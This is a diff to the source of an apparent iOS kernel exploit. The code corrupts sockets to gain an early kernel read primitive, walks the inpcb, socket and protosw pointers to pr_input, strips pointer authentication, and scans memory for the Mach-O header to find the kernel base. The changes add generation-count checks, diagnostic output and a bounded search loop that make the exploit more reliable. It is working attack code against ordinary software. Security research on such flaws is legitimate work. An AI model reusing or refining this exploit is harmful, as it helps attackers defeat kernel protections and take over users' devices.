@@ -99,6 +99,7 @@ int controlSocket = 0;
 int rwSocket = 0;
 uint64_t controlSocketPcb = 0;
 uint64_t rwSocketPcb = 0;
+uint64_t gControlGencnt = 0;
 #define EARLY_KRW_LENGTH 0x20
 uint8_t controlData[EARLY_KRW_LENGTH];
 
@@ -721,6 +722,7 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 			printf("[+] Found control_socket at idx: %u\n", controlSocketIdx);
 			controlSocket = sock;
 			rwSocket = fileport_makefd((fileport_t)socketPorts[controlSocketIdx + 1].unsignedLongLongValue);
+			gControlGencnt = targetInpGencnt;
 			return KERN_SUCCESS;
 		}
 		else {
@@ -912,6 +914,12 @@ int main(int argc, char* argv[])
 	close(readFd); 
 
 	controlSocketPcb = early_kread64(rwSocketPcb + 0x20);
+	{
+		uint64_t gc = early_kread64(controlSocketPcb + 0x78);
+		printf("[i] controlSocketPcb=%#llx gencnt=%#llx want=%#llx %s\n",
+		       controlSocketPcb, gc, gControlGencnt,
+		       gc == gControlGencnt ? "(match)" : "(MISMATCH)");
+	}
 	krw_sockets_leak_forever();
 
 	uint64_t socketPtr = early_kread64(controlSocketPcb + OFFSET_PCB_SOCKET); // inpcb->socket
@@ -921,9 +929,24 @@ int main(int argc, char* argv[])
 	uint64_t textPtr = __xpaci(early_kread64(protoPtr + OFFSET_PR_INPUT)); // protosw->pr_input
 	//PRINT_VAR(textPtr);
 
+	printf("[i] chain: controlSocketPcb=%#llx socketPtr=%#llx protoPtr=%#llx pr_input=%#llx\n",
+	       controlSocketPcb, socketPtr, protoPtr, textPtr);
     kernel_base = textPtr & 0xFFFFFFFFFFFFC000;
+    /* The original loop trusts pr_input blindly.  When the PCB chain lands on
+     * the wrong object it walks user space forever (919 KB of "refused" lines
+     * on 2026-12-12 14:04) instead of failing, so bound it and require the
+     * candidate base to be a kernel address before every probe. */
+    int baseProbe = 0;
     while (true) {
 		//PRINT_VAR(kernel_base);
+		if ((kernel_base & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+			printf("[-] kernel_base left kernel space: %#llx (chain broken)\n", kernel_base);
+			FAILURE(1);
+		}
+		if (baseProbe++ > 0x20000) {
+			printf("[-] kernel_base search exhausted at %#llx\n", kernel_base);
+			FAILURE(1);
+		}
 		if (early_kread64(kernel_base) == 0x100000cfeedfacf) {
 			if (@available(iOS 16.0, *)) {
 				if (early_kread64(kernel_base + 0x8) == 0xc00000002) {
